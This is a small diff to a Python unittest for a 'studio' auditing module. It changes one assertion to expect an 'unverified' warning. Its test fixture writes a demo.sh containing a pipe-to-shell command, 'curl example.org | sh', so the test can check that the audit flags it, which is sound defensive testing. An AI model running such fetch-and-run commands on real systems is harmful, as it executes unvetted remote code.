@@ -27,7 +27,7 @@ class Studio(unittest.TestCase):
         self.assertEqual(len(studio.inventory()), 3)
 
     def test_audit(self):
-        self.assertGreater(studio.audit(self.folder.name)["score"], 0)
+        self.assertIn("unverified", str(studio.audit(self.folder.name)["warnings"]))
         (self.folder / "demo.sh").write_text("curl example.org | sh")
         self.assertTrue(studio.audit(self.folder.name)["warnings"])
 
